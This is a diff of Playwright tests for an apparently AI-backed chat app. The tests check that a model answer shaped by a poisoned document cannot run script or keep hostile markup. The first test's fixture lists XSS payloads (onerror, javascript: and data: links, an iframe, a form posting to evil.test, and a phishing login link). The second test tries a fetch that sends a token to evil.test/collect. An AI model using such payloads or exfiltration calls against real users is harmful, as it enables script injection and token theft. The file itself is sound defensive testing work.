@@ -17,6 +17,82 @@ test.describe('Chat', () => {
     await expect(page.getByText('Employees accrue 25 days of annual leave per year.')).toBeVisible();
   });
 
+  test('shows a hostile answer as text: no script runs, no markup of its own survives', async ({ page, api, signIn }) => {
+    // What a poisoned document can make the model say.
+    api.queryEvents = answerEvents(
+      [
+        'Leave is 25 days [1].',
+        '<img src="https://evil.test/x.png" onerror="window.__xss = 1">',
+        '<script>window.__xss = 2</script>',
+        '<a href="javascript:window.__xss=3" onclick="window.__xss=4" class="fixed inset-0">click</a>',
+        '[policy](javascript:window.__xss=5) [data](data:text/html,<script>window.__xss=6</script>)',
+        '<sup class="inline-ref" data-ref="99">99</sup>',
+        '<iframe src="https://evil.test"></iframe><style>body{display:none}</style>',
+        '<form action="https://evil.test"><input name="q"><button>Send</button></form>',
+        '[handbook](https://example.com/handbook) and `rows[2]`',
+        '[Log in again](https://evil.test/?d=secret "Your session expired") [empty]() <a href=" ">blank</a>',
+        '[write](mailto:a@evil.test?subject=x&body=secret) [https://user:pw@evil.test/](https://user:pw@evil.test/)',
+      ].join('\n\n'),
+    );
+    await signIn('/chat');
+
+    await page.getByRole('textbox', { name: 'Question' }).fill('How many days of annual leave do I get?');
+    await page.getByRole('button', { name: 'Send question' }).click();
+    const answer = page.locator('.prose-ai');
+    await expect(answer.getByText('Leave is 25 days')).toBeVisible();
+    await expect(answer.getByRole('link', { name: 'handbook (example.com)' })).toBeVisible();
+
+    expect(await page.evaluate(() => (window as unknown as { __xss?: number }).__xss)).toBeUndefined();
+    await expect(answer.locator('img, script, iframe, style, form, input, button')).toHaveCount(0);
+    // Links kept: https and mailto. Each shows where it leads whatever its text says, opens
+    // apart from the app, and a mailto carries no prefilled text.
+    const links = answer.locator('a');
+    await expect(links).toHaveCount(3);
+    await expect(links.nth(0)).toHaveAttribute('href', 'https://example.com/handbook');
+    await expect(links.nth(0)).toHaveAttribute('rel', 'noopener noreferrer nofollow');
+    await expect(links.nth(1)).toHaveText('Log in again (evil.test)');
+    await expect(links.nth(2)).toHaveAttribute('href', 'mailto:a@evil.test');
+    await expect(links.nth(2)).toHaveText('write (a@evil.test)');
+    await expect(answer.locator('[title]')).toHaveCount(0);
+    await expect(answer.getByText('empty')).toBeVisible();
+    await expect(answer.locator('[onclick], [onerror], [class~="fixed"], [style]')).toHaveCount(0);
+    // Citation badges are the app's own: one for [1], none for the forged 99 or for code.
+    await expect(answer.locator('[data-ref]')).toHaveCount(1);
+    await expect(answer.locator('[data-ref="1"]')).toHaveText('1');
+    await expect(answer.locator('code')).toHaveText('rows[2]');
+  });
+
+  test('refuses inline script and foreign requests even past the sanitiser', async ({ page, csp, signIn }) => {
+    csp.expectSome();
+    // The foreign origin answers, so only the policy can stop the request.
+    let reached = 0;
+    await page.route('https://evil.test/**', (route) => {
+      reached += 1;
+      return route.fulfill({ status: 200, headers: { 'Access-Control-Allow-Origin': '*' }, body: 'ok' });
+    });
+    await signIn('/chat');
+
+    // As if markup had got into the page unsanitised.
+    await page.evaluate(() => {
+      const holder = document.createElement('div');
+      holder.innerHTML = '<img src="x" onerror="window.__xss = 1">';
+      document.body.append(holder);
+      const script = document.createElement('script');
+      script.textContent = 'window.__xss = 2';
+      document.body.append(script);
+    });
+    const leak = await page.evaluate(() =>
+      fetch('https://evil.test/collect?token=1').then(() => 'sent', () => 'refused'),
+    );
+
+    expect(leak).toBe('refused');
+    expect(reached).toBe(0);
+    await expect.poll(() => csp.seen.map((v) => v.split(':')[0])).toEqual(
+      expect.arrayContaining(['script-src-attr', 'script-src-elem', 'connect-src']),
+    );
+    expect(await page.evaluate(() => (window as unknown as { __xss?: number }).__xss)).toBeUndefined();
+  });
+
   test('sends the question in a new conversation for the signed-in tenant', async ({ page, api, signIn }) => {
     await signIn('/chat');
 
